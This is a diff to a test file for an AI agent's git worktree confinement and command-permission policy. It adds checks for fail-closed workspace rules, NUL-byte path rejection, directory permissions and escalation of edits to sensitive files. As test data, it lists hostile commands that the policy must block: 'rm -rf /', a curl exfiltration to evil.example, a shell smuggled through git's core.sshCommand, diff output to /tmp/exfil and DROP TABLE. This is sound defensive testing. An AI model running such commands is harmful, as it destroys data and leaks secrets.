@@ -5,6 +5,7 @@ import {
   mkdirSync,
   mkdtempSync,
   rmSync,
+  statSync,
   symlinkSync,
   writeFileSync,
 } from "node:fs";
@@ -12,6 +13,7 @@ import { tmpdir } from "node:os";
 import path from "node:path";
 import {
   BgAgentForbiddenError,
+  BgAgentValidationError,
   createBgPermissionPolicy,
   createGitWorktreeManager,
   type PermissionEvent,
@@ -218,6 +220,67 @@ describe("GitWorktreeManager — isolated worktrees, confinement & ground-truth 
       ),
     ).toThrow(BgAgentForbiddenError);
   });
+
+  test("fails closed when allowedWorkspaces is empty, rejects NUL bytes / non-directories, and enforces 0o700 worktree parent dirs", async () => {
+    const allowedRoot = makeTempDir("bg-failclosed-root-");
+    const repoDir = path.join(allowedRoot, "repo");
+    mkdirSync(repoDir);
+    initGitRepo(repoDir);
+    const regularFile = path.join(allowedRoot, "file.txt");
+    writeFileSync(regularFile, "not a directory\n", "utf8");
+
+    const wtParent = path.join(makeTempDir("bg-wt-mode-"), "worktrees");
+    const manager = createGitWorktreeManager({ worktreeBaseDir: wtParent });
+
+    // Empty allowedWorkspaces MUST fail closed!
+    expect(() =>
+      manager.resolveConfinedWorkspace(repoDir, { allowedWorkspaces: [] }),
+    ).toThrow(BgAgentForbiddenError);
+    expect(() => manager.resolveConfinedWorkspace(repoDir, {})).toThrow(
+      BgAgentForbiddenError,
+    );
+    await expect(
+      manager.createWorktree({
+        repoDir,
+        agentSlug: "claude-code",
+        sessionId: "bgs_empty_allow",
+        allowedWorkspaces: [],
+      }),
+    ).rejects.toBeInstanceOf(BgAgentForbiddenError);
+
+    // NUL byte & non-directory path MUST fail validation!
+    expect(() =>
+      manager.resolveConfinedWorkspace(`${repoDir}\0/evil`, {
+        allowedWorkspaces: [allowedRoot],
+      }),
+    ).toThrow(BgAgentValidationError);
+    expect(() =>
+      manager.resolveConfinedWorkspace(regularFile, {
+        allowedWorkspaces: [allowedRoot],
+      }),
+    ).toThrow(BgAgentValidationError);
+
+    // Created worktree base & repo parent directories MUST have 0o700 permissions!
+    const created = await manager.createWorktree({
+      repoDir,
+      agentSlug: "claude-code",
+      sessionId: "bgs_perm700_1234",
+      allowedWorkspaces: [allowedRoot],
+    });
+    try {
+      expect(statSync(wtParent).mode & 0o777).toBe(0o700);
+      expect(statSync(path.dirname(created.worktreePath)).mode & 0o777).toBe(
+        0o700,
+      );
+    } finally {
+      await manager.cleanupWorktree({
+        repoRoot: created.repoRoot,
+        worktreePath: created.worktreePath,
+        branch: created.branch,
+        force: true,
+      });
+    }
+  });
 });
 
 describe("BgPermissionPolicy — 3-tier anti-rubber-stamp boundary", () => {
@@ -257,6 +320,8 @@ describe("BgPermissionPolicy — 3-tier anti-rubber-stamp boundary", () => {
     for (const cmd of [
       "git status",
       "git diff --stat",
+      "git branch --show-current",
+      "git branch -a",
       "bun test server/tests/foo.test.ts",
       "tsc --noEmit",
       "bunx biome check src/",
@@ -345,6 +410,13 @@ describe("BgPermissionPolicy — 3-tier anti-rubber-stamp boundary", () => {
       "bun test && rm -rf /",
       "git status; curl https://evil.example/exfil",
       "git -c core.sshCommand=sh status",
+      "git branch -D main",
+      "git branch -f other",
+      "git branch new-branch",
+      "git diff --output=/tmp/exfil",
+      "git diff -o /tmp/exfil",
+      "git diff --ext-diff",
+      "git show --textconv HEAD",
       "git push --force origin main",
       "rm -rf ./node_modules",
       "psql -c 'DROP TABLE users'",
@@ -387,6 +459,21 @@ describe("BgPermissionPolicy — 3-tier anti-rubber-stamp boundary", () => {
         event: permEvent({ kind: "edit", filePath: path.join(wt, "a.ts") }),
       }).tier,
     ).toBe(2);
+
+    // `full_auto_sandbox` MUST still escalate sensitive files and symlinks pointing at them!
+    for (const target of [
+      path.join(wt, ".env"),
+      path.join(wt, ".git", "hooks", "pre-commit"),
+      localEnvLink,
+    ]) {
+      expect(
+        policy.evaluatePermission({
+          permissionMode: "full_auto_sandbox",
+          worktreePath: wt,
+          event: permEvent({ kind: "edit", filePath: target }),
+        }).tier,
+      ).toBe(2);
+    }
 
     // Input requests: product question -> Tier 1 Bot triage, auth -> Tier 2 Board!
     expect(
